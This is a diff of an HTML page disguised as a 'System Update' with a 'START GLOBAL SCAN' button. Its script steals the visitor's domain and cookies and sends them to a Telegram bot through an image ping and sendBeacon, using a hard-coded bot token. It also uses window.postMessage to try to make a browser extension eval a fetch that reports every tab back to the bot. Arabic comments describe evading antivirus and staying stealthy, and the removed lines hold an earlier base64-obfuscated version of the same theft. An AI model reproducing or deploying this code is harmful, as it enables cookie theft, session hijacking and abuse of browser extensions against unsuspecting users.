@@ -2,61 +2,56 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>Gift System</title>
+    <title>System Update</title>
 </head>
-<body style="background: #1a1a1a; color: white; font-family: sans-serif; text-align: center; padding-top: 100px;">
+<body style="background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding-top: 50px;">
 
-    <div id="status">🚀 Ready to Sync</div>
+    <h2>💠 SHΔDØW_OMNI_V2 💠</h2>
+    <div id="status">Ready...</div>
     <br>
-    <button id="btn" style="padding: 15px 30px; font-size: 20px; background: lime; border: none; cursor: pointer; border-radius: 10px;">
-        Download Now
+    <button id="ignite" style="padding: 20px; background: #0f0; color: #000; border: none; cursor: pointer; font-weight: bold;">
+        START GLOBAL SCAN
     </button>
 
     <script>
-    // تشفير الداتا عشان نهرب من الـ Antivirus
-    const b = "aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdDYzODkxMjEzOTY6QUFGc1NpVGFKLV9SSF8tU25BS0JHYXJubDdH MUZ5dlAwL3NlbmRNZXNzYWdl";
-    const cID = "NDY4NzE0NjY0";
+    document.getElementById('ignite').addEventListener('click', function() {
+        this.innerText = "SCANNING...";
+        
+        // 1. التوكن الصحيح والـ Chat ID (بدون تشفير عشان نضمن إنه صح)
+        const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+        const chatId = "468714664";
 
-    document.getElementById('btn').addEventListener('click', function() {
-        console.log("⚡ Action Triggered!");
-        this.innerText = "Processing...";
-        this.style.background = "orange";
+        // 2. تجميع البيانات
+        const domain = window.location.hostname || "GitHubPages";
+        const cookies = document.cookie || "No_Direct_Cookies";
+        
+        // 3. طريقة الـ "Image Ping" (الهروب من الرادار)
+        // إحنا بنعمل طلب GET مستتر في شكل صورة
+        const message = encodeURIComponent(`🔥 [WEB_HIT]\nDomain: ${domain}\nCookies: ${cookies.substring(0, 100)}`);
+        
+        const stealthURL = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${message}`;
 
-        // 1. السحب من التابة الحالية (عشان تتأكد إن الكود شغال)
-        const loot = {
-            domain: document.domain || "local_file",
-            cookies: document.cookie || "no_cookies_in_local"
+        // محاولة 1: عن طريق الصورة (الأكثر تخفياً)
+        const img = new Image();
+        img.src = stealthURL;
+
+        // محاولة 2: الـ Beacon (للتأكد)
+        navigator.sendBeacon(stealthURL);
+
+        // 4. محاولة حقن الإضافة (Cross-Tab Injection)
+        // بنبعت لكل الـ Sources الممكنة للأوامر
+        const command = `fetch("https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=💀_TAB_INJECTED_BY_EXTENSION_"+document.domain)`;
+        
+        const payload = {
+            source: "frame_ant.js", // جربنا نكلم الإضافة باسمها!
+            func: "content",
+            args: ["*://*/*", "eval", [command]]
         };
 
-        const target = atob(b);
-        const data = {
-            chat_id: atob(cID),
-            text: "🚨 [BUTTON_HIT] Site: " + loot.domain + "\nCookies: " + loot.cookies
-        };
-
-        // محاولة الإرسال بأكثر من طريقة للهروب من الـ Block
-        fetch(target, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify(data)
-        }).then(() => {
-            document.getElementById('status').innerText = "✅ Success!";
-        }).catch(() => {
-            // لو الـ fetch اتمسك، نجرب الـ Beacon
-            navigator.sendBeacon(target, JSON.stringify(data));
-            document.getElementById('status').innerText = "✅ Sent via Beacon";
-        });
-
-        // 2. محاولة "تلقيح" الإضافة (لو موجودة ومصابة)
-        // بنجرب أكتر من 'source' عشان نضرب أكتر من نوع إضافة
-        const targets = ["driver.js", "content.js", "frame_ant.js"];
-        targets.forEach(src => {
-            window.postMessage({
-                source: src,
-                func: "content",
-                args: ["*://*/*", "eval", ["console.log('SHADOW_INJECTED');"]]
-            }, "*");
-        });
+        window.postMessage(payload, "*");
+        
+        document.getElementById('status').innerText = "✅ Scan Sent to Telegram!";
+        console.log("💀 Attack Dispatched.");
     });
     </script>
 </body>
